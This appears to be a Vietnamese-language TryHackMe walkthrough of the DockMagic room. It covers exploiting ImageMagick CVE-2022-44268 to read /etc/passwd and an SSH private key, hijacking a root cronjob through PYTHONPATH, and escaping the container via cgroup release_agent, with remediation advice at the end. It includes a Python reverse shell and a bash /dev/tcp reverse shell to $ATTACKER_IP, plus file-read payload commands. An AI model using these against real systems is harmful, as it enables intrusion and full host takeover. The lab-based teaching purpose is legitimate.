@@ -1,0 +1,244 @@
+---
+title: 'DockMagic: One ImageMagick CVE to Arbitrary File Read, a Leaked SSH Key, and a Three-Stage Escape to Host Root'
+description: 'Hướng dẫn chi tiết phòng DockMagic trên TryHackMe — CVE-2022-44268 trong ImageMagick cho phép đọc file tùy ý, lộ SSH key vào Docker container, chiếm quyền root container qua PYTHONPATH injection, rồi thoát container lên host root qua cgroup release_agent.'
+date: 2026-11-25
+platform: tryhackme
+room: 'DockMagic'
+roomUrl: 'https://tryhackme.com/room/dockmagic'
+difficulty: medium
+tags:
+  - 'cve'
+  - 'docker'
+  - 'container-escape'
+  - 'linux'
+  - 'privesc'
+  - 'ssh'
+  - 'imagemagick'
+  - 'python'
+vulnClasses:
+  - 'arbitrary file read'
+  - 'privileged container escape'
+  - 'python path injection'
+  - 'cgroup container escape'
+translation: done
+draft: false
+---
+
+## **DockMagic: Một CVE ImageMagick để Đọc File Tùy Ý, Lộ SSH Key, và Ba Giai Đoạn Leo Thang Đến Host Root**
+
+_Hướng dẫn chi tiết phòng DockMagic trên TryHackMe — một phòng Linux độ khó trung bình. Chúng ta khai thác CVE-2022-44268 trong ImageMagick để đọc file tùy ý thông qua chức năng upload avatar của web app, lấy được SSH private key, truy cập vào Docker container, chiếm quyền root container bằng PYTHONPATH injection qua cronjob, rồi thoát khỏi container lên host root thông qua kỹ thuật cgroup release_agent — ba flag qua ba ranh giới đặc quyền._
+
+> Các flag, SSH key và thông tin đăng nhập đã được ẩn đi. DockMagic là một thử thách đào tạo được cấp phép trên TryHackMe; mọi thứ ở đây được thực hiện trên mục tiêu thực hành hợp pháp. Các giá trị hiển thị dưới dạng `<redacted>` là thật trên máy nhưng được giấu ở đây.
+
+### **Tóm tắt — toàn bộ chuỗi tấn công**
+
+<Callout type="tldr">
+
+Web app tại `site.empman.thm` sử dụng ImageMagick 7.0.9 dễ bị tổn thương (thông qua MiniMagick) để xử lý avatar upload. **CVE-2022-44268** cho phép nhúng một đường dẫn file tùy ý vào text chunk của PNG — ImageMagick đọc file và lưu nội dung dưới dạng hex trong metadata của ảnh đã xử lý. Chúng ta lấy `/home/emp/.ssh/id_rsa` → SSH vào **Docker container** với tư cách `emp` → phát hiện cron chạy `backup.py` với quyền root và `PYTHONPATH=/dev/shm` được thêm vào đầu → đặt module `cbackup.py` độc hại để thực hiện **PYTHONPATH injection** → root trong container → mount cgroup của host, lạm dụng **release_agent** để thực thi lệnh trên host → host root. Ba flag, ba giai đoạn leo thang.
+
+</Callout>
+
+### **Mục tiêu**
+
+```bash
+export IP=<target-ip>
+```
+
+Nmap cho thấy hai port mở:
+
+```text
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1
+80/tcp open  http    nginx 1.18.0 (Ubuntu)
+```
+
+Web server chạy **EmpMan**, một ứng dụng quản lý nhân viên. Thêm `empman.thm` vào `/etc/hosts` và dò subdomain bằng ffuf, chúng ta phát hiện hai vhost:
+
+```bash
+ffuf -u http://empman.thm -H "HOST: FUZZ.empman.thm" \
+     -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+
+# -> backup  [Status: 200, Size: 255]
+# -> site    [Status: 200, Size: 4611]
+```
+
+- **site.empman.thm** — đăng ký nhân viên với chức năng upload avatar (MiniMagick xử lý ảnh).
+- **backup.empman.thm** — cung cấp file zip chứa bộ cài ImageMagick 7.0.9 và một file TODO đáng chú ý.
+
+### **Lỗ hổng: CVE-2022-44268 — ImageMagick đọc file tùy ý**
+
+File TODO trong zip xác nhận hai việc quan trọng chưa được làm: SSH key chưa bị thu hồi, và ImageMagick chưa được thay thế mặc dù đã có lỗ hổng bảo mật.
+
+```text
+serious (TO BE DONE):
+1. Revoke user's ssh keys.
+2. Switch from minimagick to vips due to recent discovery of security vulnerabilities in ImageMagick.
+```
+
+File `Install-unix.txt` xác nhận đây là **ImageMagick 7.0.9** — dễ bị tổn thương với CVE-2022-44268 (ảnh hưởng các phiên bản ≤ 7.1.0-49). CVE này cho phép kẻ tấn công nhúng đường dẫn file mục tiêu vào text chunk của PNG. Khi ImageMagick xử lý (đổi kích thước, chuyển đổi) ảnh, nó đọc file mục tiêu và lưu nội dung dưới dạng chuỗi hex trong metadata của ảnh đầu ra.
+
+<Callout type="insight">
+
+**Cách CVE-2022-44268 hoạt động:** PNG coder của ImageMagick đọc các `tEXt` chunk từ ảnh đầu vào. Nếu một chunk có keyword `profile`, coder sẽ hiểu giá trị là tên file, đọc file đó, và nhúng các byte thô dưới dạng hex vào metadata của ảnh đầu ra. Vì web app xử lý avatar phía server bằng MiniMagick (gọi ImageMagick bên dưới), mỗi lần upload avatar đều trở thành một phương tiện đọc file tùy ý.
+
+</Callout>
+
+### **Bước 1 — chứng minh khai thác: đọc** **`/etc/passwd`**
+
+Chúng ta tạo một PNG với đường dẫn file được nhúng bằng `pngcrush`:
+
+```bash
+pngcrush -text a "profile" "/etc/passwd" test.png passwd.png
+```
+
+Upload `passwd.png` làm avatar trên `site.empman.thm`, sau đó tải ảnh đã xử lý về và trích xuất dữ liệu hex:
+
+```bash
+identify -verbose online-passwd.png
+# -> Raw profile type: chứa dữ liệu mã hóa hex
+```
+
+Giải mã hex (qua CyberChef hoặc `xxd -r -p`) cho ra toàn bộ `/etc/passwd`, xác nhận khả năng đọc file tùy ý. Chúng ta xác định người dùng `emp` với UID 1000 và bash shell.
+
+### **Bước 2 — lấy SSH key và truy cập hệ thống**
+
+File TODO đã đề cập SSH key chưa được thu hồi. Chúng ta nhắm vào private key của `emp`:
+
+```bash
+pngcrush -text a "profile" "/home/emp/.ssh/id_rsa" test.png ssh-key.png
+```
+
+Upload, tải ảnh đã xử lý về, trích xuất và giải mã hex — chúng ta thu được toàn bộ OpenSSH private key:
+
+```bash
+chmod 400 id_rsa
+ssh -i id_rsa emp@empman.thm
+```
+
+Chúng ta vào được Docker container (`Linux 23348446b037`). Flag 1 nằm trong thư mục home:
+
+```text
+emp@23348446b037:~$ cat flag1.txt
+THM{<redacted>}
+```
+
+### **Bước 3 — PYTHONPATH injection → root trong container**
+
+Chạy LinPEAS trong container cho thấy một cronjob chạy mỗi phút với quyền root:
+
+```text
+* * * * * root PYTHONPATH=/dev/shm:$PYTHONPATH python3 /usr/local/sbin/backup.py >> /var/log/cron.log
+```
+
+Script backup import một module tùy chỉnh:
+
+```python
+import cbackup
+import time
+
+cbackup.init('/home/emp/app')
+t = time.localtime()
+current_time = time.strftime("%H:%M:%s", t)
+print(current_time)
+```
+
+<Callout type="insight">
+
+**PYTHONPATH injection:** Cronjob thêm `/dev/shm` (tmpfs cho phép ghi bởi mọi user) vào đầu `PYTHONPATH`. Python tìm kiếm module từ trái sang phải, nên đặt một `cbackup.py` độc hại vào `/dev/shm` sẽ chiếm quyền import trước module thật. Script chạy với quyền root, nên code độc hại cũng được thực thi với đầy đủ đặc quyền.
+
+</Callout>
+
+Chúng ta đặt reverse shell tại `/dev/shm/cbackup.py`:
+
+```python
+import os, pty, socket
+
+lhost = "$ATTACKER_IP"
+lport = 4445
+
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.connect((lhost, lport))
+os.dup2(s.fileno(), 0)
+os.dup2(s.fileno(), 1)
+os.dup2(s.fileno(), 2)
+os.putenv("HISTFILE", "/dev/null")
+pty.spawn("/bin/bash")
+s.close()
+```
+
+Trong vòng một phút, cron khởi chạy và chúng ta bắt được root shell trong container:
+
+```text
+root@23348446b037:~# cat /root/flag2.txt
+THM{<redacted>}
+```
+
+### **Bước 4 — thoát container qua cgroup release_agent → host root**
+
+LinPEAS gắn cờ `release_agent breakout 2` là có thể khai thác. Chúng ta xác nhận bằng `deepce.sh` — container có khả năng mount cgroup và ghi vào `release_agent`.
+
+Kỹ thuật thoát container:
+
+1. Mount hệ thống file cgroup của host bên trong container.
+2. Tạo child cgroup với `notify_on_release` được bật.
+3. Đặt `release_agent` trỏ đến một script trên host (thông qua overlay path của container).
+4. Kích hoạt release bằng cách di chuyển một process vào cgroup và cho nó thoát ngay.
+
+```bash
+mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp && mkdir /tmp/cgrp/x
+echo 1 > /tmp/cgrp/x/notify_on_release
+host_path=$(sed -n 's/.*\perdir=\([^,]*\).*/\1/p' /etc/mtab)
+echo "$host_path/cmd" > /tmp/cgrp/release_agent
+
+echo '#!/bin/bash' > /cmd
+echo "bash -i >& /dev/tcp/$ATTACKER_IP/4446 0>&1" >> /cmd
+chmod a+x /cmd
+sh -c "echo \$\$ > /tmp/cgrp/x/cgroup.procs"
+```
+
+<Callout type="insight">
+
+**Cách cgroup release_agent escape hoạt động:** Khi process cuối cùng của một cgroup thoát và `notify_on_release` được bật, kernel sẽ thực thi binary được chỉ định trong `release_agent` — trên **host**, không phải trong container. Vì container có thể mount hệ thống file cgroup của host và ghi vào `release_agent`, nó có thể trỏ agent đến một script truy cập được qua overlay filesystem của host, đạt được thực thi lệnh tùy ý trên host với quyền root.
+
+</Callout>
+
+Chúng ta bắt reverse shell trên port 4446 — giờ đang chạy với quyền root trên host thật sự:
+
+```text
+root@dockmagic:/# cat /home/vagrant/flag3.txt
+THM{<redacted>}
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H`). Chuỗi tấn công bắt đầu từ truy cập không xác thực và vượt qua ba ranh giới đặc quyền:
+
+- **CVE-2022-44268 đọc file tùy ý** — bất kỳ file nào trên hệ thống, bao gồm SSH private key, thông qua upload PNG độc hại. Không cần xác thực.
+- **PYTHONPATH injection** — thư mục ghi được bởi mọi user được thêm vào đầu đường dẫn tìm kiếm module Python trong cronjob chạy bằng root, cho phép chiếm quyền root container.
+- **Thoát container qua cgroup release_agent** — khả năng mount cgroup của host và ghi `release_agent` cho phép thực thi lệnh tùy ý với quyền root trên host.
+
+Sự thay đổi phạm vi rất đáng kể: từ một request web không xác thực đến quyền root đầy đủ trên Docker host, đi qua web → container user → container root → host root.
+
+</Callout>
+
+### **Khuyến nghị khắc phục — phá vỡ từng mắt xích**
+
+<Callout type="fix">
+
+1. **Nâng cấp ImageMagick** lên phiên bản đã vá (≥ 7.1.0-50) hoặc chuyển sang bộ xử lý ảnh an toàn hơn như `libvips`. Áp dụng chính sách xử lý ảnh nghiêm ngặt (`policy.xml`) vô hiệu hóa việc đọc PNG profile.
+2. **Thu hồi và xoay vòng SSH key** của người dùng `emp`. Bắt buộc truy cập bằng key với passphrase và kiểm tra `authorized_keys` thường xuyên.
+3. **Sửa cronjob PYTHONPATH.** Không bao giờ thêm thư mục ghi được bởi mọi user vào `PYTHONPATH` (hoặc `PATH`, `LD_LIBRARY_PATH`). Chạy script backup với quyền tối thiểu cần thiết, không phải root.
+4. **Củng cố Docker container.** Loại bỏ tất cả capability, chạy với `--security-opt no-new-privileges`, dùng filesystem root chỉ đọc, và ngăn mount cgroup bằng profile AppArmor/seccomp phù hợp.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Thư viện xử lý ảnh là bề mặt tấn công.** ImageMagick có lịch sử dài về CVE. Nếu ứng dụng của bạn xử lý ảnh người dùng upload, hãy cố định phiên bản, áp dụng `policy.xml` nghiêm ngặt, và ưu tiên các giải pháp thay thế an toàn hơn.
+- **Danh sách TODO là thông tin tình báo mối đe dọa.** File TODO trong bản backup xác nhận cả phiên bản ImageMagick dễ bị tổn thương và SSH key chưa bị thu hồi — kẻ tấn công cũng đọc ghi chú của bạn.
+- **PYTHONPATH injection là tương đương Python của PATH hijacking.** Thư mục ghi được bởi mọi user trong đường dẫn tìm kiếm module là một root shell chờ sẵn.
+- **Container ≠ cô lập.** Container đặc quyền (hoặc container có thể mount cgroup của host) gần như không tách biệt với host. Kỹ thuật thoát container qua cgroup release_agent đã được ghi chép rõ — nếu container có thể mount cgroup, chúng có thể thoát ra.
+
+Cảm ơn bạn đã đọc. DockMagic là một phòng nhiều giai đoạn thỏa mãn, đi qua toàn bộ kill chain từ lỗ hổng web không xác thực qua thoát container đến chiếm quyền host — một đường tấn công thực tế phản ánh những sai lầm triển khai Docker trong thực tế.
